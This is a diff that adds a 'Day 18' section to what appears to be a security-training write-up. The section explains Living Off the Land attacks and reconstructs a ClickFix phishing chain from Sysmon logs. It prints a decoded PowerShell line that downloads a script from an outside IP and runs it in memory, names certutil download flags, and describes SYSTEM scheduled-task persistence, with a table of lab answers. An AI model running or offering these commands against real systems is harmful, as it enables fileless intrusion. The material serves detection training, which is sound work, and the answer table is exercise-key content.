@@ -1660,9 +1660,104 @@ Files often contain more than what is visible. Magic bytes, metadata, and hidden
 
 </details>
 
+<details>
+<summary><strong>Day 18 - Homemade</strong></summary>
 
+### Day 18 - Homemade
 
+**Story**  
+An EDR alert fires for unusual outbound traffic from **WAREVILLE-DSKTP-007** (Marge Reeves’ workstation). No antivirus alerts appeared. McSkidy must reconstruct the full attack chain using Sysmon logs. The attackers used only legitimate Windows tools (Living Off the Land).
 
+---
+
+#### Learning Objectives
+- Understand Living Off the Land (LOTL) and LOLBins
+- Learn why LOTL attacks evade traditional antivirus
+- Analyse Sysmon logs to reconstruct a fileless attack chain (execution → download → persistence)
+
+---
+
+#### What is Living Off the Land (LOTL)?
+
+**Living Off the Land** means attackers use legitimate, pre-installed, trusted system tools (**LOLBins**) instead of custom malware.
+
+**Why it works well:**
+- Tools are digitally signed by Microsoft
+- Traditional AV is signature-based and looks for known-bad files
+- Activity blends into normal admin behaviour
+- Leaves less forensic residue (especially fileless techniques)
+
+**Key shift in detection:**  
+From “Is this file bad?” → “Is this normal tool being used in an abnormal way?”
+
+Useful reference: [LOLBAS Project](https://lolbas-project.github.io/)
+
+---
+
+#### Attack Chain Overview
+
+**1. Initial Access – ClickFix Phishing**
+- Fake “Verify you are human” CAPTCHA page
+- Silently copies a PowerShell command to the clipboard
+- Victim pastes and runs it via Win + R
+- Runs in the user’s context (Administrator in this case)
+
+**2. Execution – Fileless PowerShell**
+- Parent process: `explorer.exe`
+- Encoded PowerShell command (`-EncodedCommand` / `-enc`)
+- Decoded payload:
+  ```powershell
+  IEX (New-Object Net.WebClient).DownloadString('http://179.197.236.7/update.ps1')
+  ```
+- Uses `IEX` (Invoke-Expression) to run the download script directly in memory
+
+3. Download - certutil Abuse
+   - `certutil.exe` used with flags: `-urlcache -split -f`
+   - Downloads second-stage payload to: `c:\Windows\stage2.exe`
+
+Other common download LOLBins: `bitsadmin.exe`, `curl.exe`, `mshta.exe`
+
+4. Persistence - Scheduled Task
+   - Utility used: schtasks.exe
+   - Task runs as: SYSTEM
+   - Configured to run on user logon (disguised with a name similar to a legitimate Windows update task)
+
+---
+
+#### Important Sysmon Event IDs Used
+
+| Event ID | Meaning |
+| --- | --- |
+| 1 | Process Creation |
+| 3 | Network Connection |
+| 11 | File Create |
+
+---
+
+#### Lab Answers
+
+| Question | Answer |
+| --- | --- |
+| Project that catalogs Windows LOLBins | LOLBAS |
+| Parent of powershell.exe | explorer.exe |
+| URL downloaded by the PowerShell command | http://179.197.236.7/update.ps1 |
+| Command used to run the script in memory | iex (or IEX) |
+| certutil flags abused for download | -urlcache -split -f |
+| Location of downloaded file | c:\Windows\stage2.exe |
+| Native utility used for persistence | schtasks.exe |
+| User context of the scheduled task | SYSTEM |
+
+---
+
+#### Key Takeaway
+
+Attackers don’t always need custom malware. By abusing trusted Windows tools and living off the land, they can achieve execution, download, and persistence while largely avoiding traditional antivirus detection. Detection must focus on behaviour and context, not just file signatures.
+
+---
+
+**End of Day 18**
+
+</details>
 
 
 
